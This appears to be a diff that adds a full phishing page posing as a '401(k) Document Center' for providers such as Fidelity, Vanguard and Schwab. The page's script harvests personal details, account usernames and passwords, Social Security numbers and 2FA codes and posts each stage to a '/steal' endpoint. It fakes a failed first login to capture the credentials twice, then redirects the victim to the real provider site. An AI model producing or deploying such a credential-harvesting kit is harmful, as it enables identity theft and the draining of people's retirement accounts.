@@ -1,0 +1,668 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Document Portal</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #f0f2f6;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            color: #1a2634;
+        }
+        .main-wrapper {
+            max-width: 580px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 20px;
+            box-shadow: 0 4px 24px rgba(0,0,0,0.05);
+            overflow: hidden;
+        }
+        .header {
+            padding: 22px 28px 16px;
+            border-bottom: 1px solid #eaeef4;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+        .header .brand {
+            font-size: 18px;
+            font-weight: 600;
+            color: #1a2634;
+        }
+        .header .brand span { color: #0055a5; }
+        .header .secure-badge {
+            font-size: 12px;
+            color: #28a745;
+            background: #e6f4ea;
+            padding: 4px 14px;
+            border-radius: 30px;
+        }
+        .body { padding: 24px 28px 28px; }
+        .status-banner {
+            background: #f8f9fc;
+            border-radius: 12px;
+            padding: 14px 18px;
+            margin-bottom: 22px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            border-left: 3px solid #0055a5;
+        }
+        .status-banner .icon { font-size: 20px; }
+        .status-banner .text { font-size: 14px; color: #3a4a5e; }
+        .status-banner .text strong { color: #1a2634; }
+        .status-banner .text .sub {
+            font-size: 13px;
+            color: #7a8a9e;
+            display: block;
+            margin-top: 2px;
+        }
+        .error-banner {
+            background: #fde8e8;
+            border-left: 3px solid #dc3545;
+            color: #dc3545;
+            padding: 12px 16px;
+            border-radius: 8px;
+            margin-bottom: 16px;
+            font-size: 14px;
+            display: none;
+        }
+        .error-banner.show { display: block; }
+        .provider-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr 1fr;
+            gap: 10px;
+            margin-bottom: 22px;
+        }
+        .provider-card {
+            background: #f8f9fc;
+            border: 2px solid #eaeef4;
+            border-radius: 12px;
+            padding: 14px 8px;
+            text-align: center;
+            cursor: pointer;
+            transition: 0.15s;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 4px;
+            font-size: 13px;
+            font-weight: 500;
+            color: #1a2634;
+            user-select: none;
+        }
+        .provider-card:hover {
+            border-color: #0055a5;
+            background: #f0f4fe;
+        }
+        .provider-card.selected {
+            border-color: #0055a5;
+            background: #e6effa;
+            box-shadow: 0 0 0 2px rgba(0,85,165,0.1);
+        }
+        .provider-card .logo { font-size: 26px; }
+        .provider-card input[type="radio"] { 
+            position: absolute;
+            opacity: 0;
+            width: 0;
+            height: 0;
+            pointer-events: none;
+        }
+        .form-group { margin-bottom: 14px; }
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 500;
+            color: #1a2634;
+            margin-bottom: 4px;
+        }
+        .form-group label .optional {
+            font-weight: 400;
+            color: #8a9bb0;
+            font-size: 12px;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 11px 14px;
+            border: 1.5px solid #d0d6df;
+            border-radius: 10px;
+            font-size: 15px;
+            background: #fafbfc;
+            transition: 0.15s;
+        }
+        .form-group input:focus {
+            border-color: #0055a5;
+            outline: none;
+            background: #ffffff;
+            box-shadow: 0 0 0 3px rgba(0,85,165,0.06);
+        }
+        .form-row { display: flex; gap: 12px; }
+        .form-row .form-group { flex: 1; }
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background: #0055a5;
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: 0.15s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            margin-top: 4px;
+        }
+        .btn-primary:hover {
+            background: #003d7a;
+            transform: translateY(-1px);
+        }
+        .btn-primary:disabled {
+            background: #d0d6df;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .btn-primary:disabled:hover {
+            background: #d0d6df;
+            transform: none;
+        }
+        .footer {
+            margin-top: 20px;
+            padding-top: 16px;
+            border-top: 1px solid #eaeef4;
+            font-size: 12px;
+            color: #8a9bb0;
+            display: flex;
+            justify-content: space-between;
+            flex-wrap: wrap;
+            gap: 6px;
+        }
+        .footer .right { display: flex; gap: 14px; }
+        .footer .right a { color: #8a9bb0; text-decoration: none; }
+        .footer .right a:hover { color: #0055a5; }
+        .hidden { display: none !important; }
+        
+        .spinner-container {
+            text-align: center;
+            padding: 60px 20px;
+        }
+        .spinner {
+            border: 6px solid #e6f4ea;
+            border-top: 6px solid #28a745;
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .spinner-text {
+            color: #28a745;
+            font-size: 18px;
+            font-weight: 500;
+        }
+        
+        .twofa-box {
+            background: #f8f9fc;
+            border-radius: 16px;
+            padding: 30px 24px;
+            text-align: center;
+            border: 2px solid #eaeef4;
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        .twofa-box .icon {
+            font-size: 48px;
+            margin-bottom: 12px;
+        }
+        .twofa-box h3 {
+            color: #1a2634;
+            margin-bottom: 8px;
+            font-size: 20px;
+        }
+        .twofa-box p {
+            color: #7a8a9e;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+        .twofa-box input {
+            text-align: center;
+            font-size: 28px;
+            letter-spacing: 12px;
+            padding: 12px;
+            max-width: 200px;
+            margin: 0 auto 16px;
+            border: 2px solid #d0d6df;
+            border-radius: 10px;
+            font-weight: 600;
+        }
+        .twofa-box input:focus {
+            border-color: #0055a5;
+            outline: none;
+        }
+        
+        .success-card {
+            text-align: center;
+            padding: 30px 20px;
+        }
+        .success-card .check { font-size: 56px; color: #28a745; }
+        .success-card h2 {
+            color: #1a6b3a;
+            margin-top: 6px;
+            font-size: 22px;
+        }
+        .success-card p {
+            color: #2d6e47;
+            font-size: 15px;
+            max-width: 380px;
+            margin: 6px auto 0;
+        }
+        
+        @media (max-width: 500px) {
+            .provider-grid { grid-template-columns: 1fr 1fr; }
+            .form-row { flex-direction: column; gap: 0; }
+            .header { flex-direction: column; gap: 6px; align-items: flex-start; }
+            .body { padding: 16px; }
+            .twofa-box input { font-size: 22px; letter-spacing: 8px; max-width: 160px; }
+        }
+    </style>
+</head>
+<body>
+<div class="main-wrapper" id="mainWrapper">
+    <div class="header">
+        <div class="brand"><span>401(k)</span> Document Center</div>
+        <div class="secure-badge">✓ Encrypted Connection</div>
+    </div>
+    
+    <!-- STEP 1: Provider & Personal Info -->
+    <div class="body" id="step1">
+        <div class="status-banner">
+            <div class="icon">📄</div>
+            <div class="text">
+                <strong>Secure document pending</strong>
+                <span class="sub">A new 401(k) statement is available for your review.</span>
+            </div>
+        </div>
+        <div style="font-size:13px; font-weight:500; color:#1a2634; margin-bottom:8px;">
+            Select your 401(k) provider:
+        </div>
+        <div class="provider-grid" id="providerGrid">
+            <label class="provider-card" data-provider="fidelity" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="fidelity" />
+                <span class="logo">🏦</span> Fidelity
+            </label>
+            <label class="provider-card" data-provider="vanguard" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="vanguard" />
+                <span class="logo">📈</span> Vanguard
+            </label>
+            <label class="provider-card" data-provider="schwab" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="schwab" />
+                <span class="logo">💰</span> Schwab
+            </label>
+            <label class="provider-card" data-provider="adp" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="adp" />
+                <span class="logo">👥</span> ADP
+            </label>
+            <label class="provider-card" data-provider="paychex" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="paychex" />
+                <span class="logo">📋</span> Paychex
+            </label>
+            <label class="provider-card" data-provider="empower" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="empower" />
+                <span class="logo">🛡️</span> Empower
+            </label>
+            <label class="provider-card" data-provider="principal" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="principal" />
+                <span class="logo">☂️</span> Principal
+            </label>
+            <label class="provider-card" data-provider="transamerica" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="transamerica" />
+                <span class="logo">🏛️</span> Transamerica
+            </label>
+            <label class="provider-card" data-provider="other" onclick="selectProvider(this)">
+                <input type="radio" name="provider" value="other" />
+                <span class="logo">❓</span> Other
+            </label>
+        </div>
+        <div class="form-group">
+            <label>Full Name <span class="optional">(as it appears on your account)</span></label>
+            <input type="text" id="fullName" placeholder="John A. Doe" />
+        </div>
+        <div class="form-group">
+            <label>Work Email</label>
+            <input type="email" id="workEmail" placeholder="john.doe@company.com" />
+        </div>
+        <div class="form-row">
+            <div class="form-group">
+                <label>Phone Number</label>
+                <input type="text" id="phone" placeholder="(555) 123-4567" />
+            </div>
+            <div class="form-group">
+                <label>Date of Birth <span class="optional">(MM/DD/YYYY)</span></label>
+                <input type="text" id="dob" placeholder="06/15/1980" />
+            </div>
+        </div>
+        <button class="btn-primary" onclick="submitStep1()">
+            🔐 Continue to Document
+        </button>
+        <div class="footer">
+            <span>🔒 256-bit SSL encryption</span>
+            <div class="right">
+                <a href="#">Privacy</a>
+                <a href="#">Contact</a>
+            </div>
+        </div>
+    </div>
+    
+    <!-- STEP 2: Login Credentials -->
+    <div class="body hidden" id="step2">
+        <div class="status-banner" style="border-left-color: #28a745;">
+            <div class="icon">🔐</div>
+            <div class="text">
+                <strong>Verify your identity</strong>
+                <span class="sub">Enter your <span id="providerNameDisplay">Fidelity</span> credentials to view the document.</span>
+            </div>
+        </div>
+        <div class="error-banner" id="errorBanner">
+            ⚠️ One or more credentials are incorrect. Please try again.
+        </div>
+        <div class="form-group">
+            <label>Username or Email</label>
+            <input type="text" id="loginEmail" placeholder="Enter your username or email" />
+        </div>
+        <div class="form-group">
+            <label>Password</label>
+            <input type="password" id="loginPassword" placeholder="Enter your password" />
+        </div>
+        <div class="form-group">
+            <label>SSN</label>
+            <input type="text" id="loginSSN" placeholder="XXX-XX-XXXX" maxlength="11" />
+        </div>
+        <button class="btn-primary" id="loginBtn" onclick="submitStep2()">
+            🔐 Login
+        </button>
+        <div class="footer" style="margin-top:16px;">
+            <span>⏳ Session expires in 12:47</span>
+            <div class="right">
+                <a href="#" onclick="goBack(); return false;">Change provider</a>
+            </div>
+        </div>
+    </div>
+    
+    <!-- SPINNER STEP -->
+    <div class="body hidden" id="spinnerStep">
+        <div class="spinner-container">
+            <div class="spinner"></div>
+            <div class="spinner-text">Verifying credentials...</div>
+        </div>
+    </div>
+    
+    <!-- STEP 3: 2FA Code -->
+    <div class="body hidden" id="step3">
+        <div class="status-banner" style="border-left-color: #28a745;">
+            <div class="icon">📱</div>
+            <div class="text">
+                <strong>Two-Factor Authentication</strong>
+                <span class="sub">Enter the verification code sent to your device.</span>
+            </div>
+        </div>
+        <div class="twofa-box">
+            <div class="icon">🔑</div>
+            <h3>Verification Code</h3>
+            <p>Enter the 4-6 digit code from your authenticator app or SMS</p>
+            <input type="text" id="twofaCode" placeholder="••••••" maxlength="6" autofocus />
+            <button class="btn-primary" id="twofaBtn" onclick="submitStep3()" disabled>
+                ✅ Verify & View
+            </button>
+        </div>
+        <div class="footer" style="margin-top:16px;">
+            <span>⏳ Session expires in 11:32</span>
+            <div class="right">
+                <a href="#" onclick="location.reload();">Resend code</a>
+            </div>
+        </div>
+    </div>
+    
+    <!-- SUCCESS -->
+    <div class="body hidden" id="stepSuccess">
+        <div class="success-card">
+            <div class="check">✓</div>
+            <h2>Identity Verified</h2>
+            <p id="successMessage">You now have full access to your document. Redirecting...</p>
+        </div>
+    </div>
+</div>
+
+<script>
+    const WEBHOOK = '/steal';
+    
+    const providerNames = {
+        'fidelity': 'Fidelity Investments',
+        'vanguard': 'Vanguard',
+        'schwab': 'Charles Schwab',
+        'adp': 'ADP Retirement',
+        'paychex': 'Paychex Flex',
+        'empower': 'Empower Retirement',
+        'principal': 'Principal Financial',
+        'transamerica': 'Transamerica',
+        'other': 'Your Provider'
+    };
+    const providerURLs = {
+        'fidelity': 'https://www.fidelity.com',
+        'vanguard': 'https://www.vanguard.com',
+        'schwab': 'https://www.schwab.com',
+        'adp': 'https://www.adp.com',
+        'paychex': 'https://www.paychex.com',
+        'empower': 'https://www.empower.com',
+        'principal': 'https://www.principal.com',
+        'transamerica': 'https://www.transamerica.com',
+        'other': 'https://www.google.com'
+    };
+    
+    let captured = {
+        provider: '',
+        fullName: '',
+        workEmail: '',
+        phone: '',
+        dob: '',
+        loginEmail: '',
+        loginPassword: '',
+        ssn: '',
+        mfa: ''
+    };
+    
+    let loginAttempts = 0;
+    let selectedProvider = null;
+    
+    // Provider selection function
+    function selectProvider(element) {
+        // Deselect all
+        document.querySelectorAll('.provider-card').forEach(card => {
+            card.classList.remove('selected');
+        });
+        // Select this one
+        element.classList.add('selected');
+        // Check the radio
+        const radio = element.querySelector('input[type="radio"]');
+        radio.checked = true;
+        selectedProvider = radio.value;
+    }
+    
+    // 2FA input validation
+    document.getElementById('twofaCode').addEventListener('input', function() {
+        const code = this.value.replace(/\D/g, '');
+        const btn = document.getElementById('twofaBtn');
+        if (code.length >= 4 && code.length <= 6) {
+            btn.disabled = false;
+        } else {
+            btn.disabled = true;
+        }
+    });
+    
+    // Auto-format SSN
+    document.getElementById('loginSSN').addEventListener('input', function(e) {
+        let value = this.value.replace(/\D/g, '');
+        if (value.length > 9) value = value.slice(0, 9);
+        let formatted = '';
+        if (value.length > 0) {
+            formatted += value.slice(0, 3);
+            if (value.length >= 4) {
+                formatted += '-' + value.slice(3, 5);
+            }
+            if (value.length >= 6) {
+                formatted += '-' + value.slice(5, 9);
+            }
+        }
+        this.value = formatted;
+    });
+    
+    function submitStep1() {
+        // Get selected provider
+        const providerEl = document.querySelector('input[name="provider"]:checked');
+        if (!providerEl) {
+            alert('Please select your 401(k) provider.');
+            return;
+        }
+        
+        const fullName = document.getElementById('fullName').value.trim();
+        const workEmail = document.getElementById('workEmail').value.trim();
+        const phone = document.getElementById('phone').value.trim();
+        const dob = document.getElementById('dob').value.trim();
+        
+        if (!fullName || !workEmail) {
+            alert('Please enter your full name and work email.');
+            return;
+        }
+        
+        captured.provider = providerEl.value;
+        captured.fullName = fullName;
+        captured.workEmail = workEmail;
+        captured.phone = phone;
+        captured.dob = dob;
+        
+        sendToC2({ step: 1, data: captured });
+        
+        document.getElementById('providerNameDisplay').textContent = providerNames[captured.provider] || captured.provider;
+        document.getElementById('step1').classList.add('hidden');
+        document.getElementById('step2').classList.remove('hidden');
+        document.getElementById('errorBanner').classList.remove('show');
+        document.getElementById('loginBtn').disabled = false;
+        loginAttempts = 0;
+    }
+    
+    function submitStep2() {
+        const loginEmail = document.getElementById('loginEmail').value.trim();
+        const loginPassword = document.getElementById('loginPassword').value.trim();
+        const ssn = document.getElementById('loginSSN').value.trim();
+        
+        if (!loginEmail || !loginPassword || !ssn) {
+            alert('Please fill in all fields.');
+            return;
+        }
+        
+        captured.loginEmail = loginEmail;
+        captured.loginPassword = loginPassword;
+        captured.ssn = ssn;
+        
+        // First attempt: show error, clear fields, send to Telegram
+        if (loginAttempts === 0) {
+            sendToC2({ step: 2, data: captured, attempt: 1 });
+            
+            document.getElementById('loginEmail').value = '';
+            document.getElementById('loginPassword').value = '';
+            document.getElementById('loginSSN').value = '';
+            
+            document.getElementById('errorBanner').classList.add('show');
+            
+            loginAttempts = 1;
+            return;
+        }
+        
+        // Second attempt: send to Telegram, show spinner, then 2FA
+        if (loginAttempts === 1) {
+            sendToC2({ step: 2, data: captured, attempt: 2 });
+            
+            document.getElementById('errorBanner').classList.remove('show');
+            document.getElementById('loginBtn').disabled = true;
+            
+            document.getElementById('step2').classList.add('hidden');
+            document.getElementById('spinnerStep').classList.remove('hidden');
+            
+            setTimeout(() => {
+                document.getElementById('spinnerStep').classList.add('hidden');
+                document.getElementById('step3').classList.remove('hidden');
+                document.getElementById('twofaCode').value = '';
+                document.getElementById('twofaBtn').disabled = true;
+                document.getElementById('twofaCode').focus();
+                document.getElementById('loginBtn').disabled = false;
+            }, 5000);
+            
+            return;
+        }
+    }
+    
+    function submitStep3() {
+        const mfa = document.getElementById('twofaCode').value.replace(/\D/g, '');
+        
+        if (mfa.length < 4 || mfa.length > 6) {
+            alert('Please enter a valid 4-6 digit code.');
+            return;
+        }
+        
+        captured.mfa = mfa;
+        
+        sendToC2({ step: 3, data: captured });
+        
+        document.getElementById('step3').classList.add('hidden');
+        document.getElementById('stepSuccess').classList.remove('hidden');
+        
+        setTimeout(() => {
+            window.location.href = providerURLs[captured.provider] || 'https://www.google.com';
+        }, 3000);
+    }
+    
+    function goBack() {
+        document.getElementById('step2').classList.add('hidden');
+        document.getElementById('step1').classList.remove('hidden');
+        document.getElementById('errorBanner').classList.remove('show');
+        loginAttempts = 0;
+    }
+    
+    function sendToC2(payload) {
+        fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        }).catch(() => {});
+    }
+    
+    // Enter key support
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+            if (!document.getElementById('step1').classList.contains('hidden')) {
+                submitStep1();
+            } else if (!document.getElementById('step2').classList.contains('hidden')) {
+                submitStep2();
+            } else if (!document.getElementById('step3').classList.contains('hidden')) {
+                const btn = document.getElementById('twofaBtn');
+                if (!btn.disabled) {
+                    submitStep3();
+                }
+            }
+        }
+    });
+</script>
+</body>
+</html>
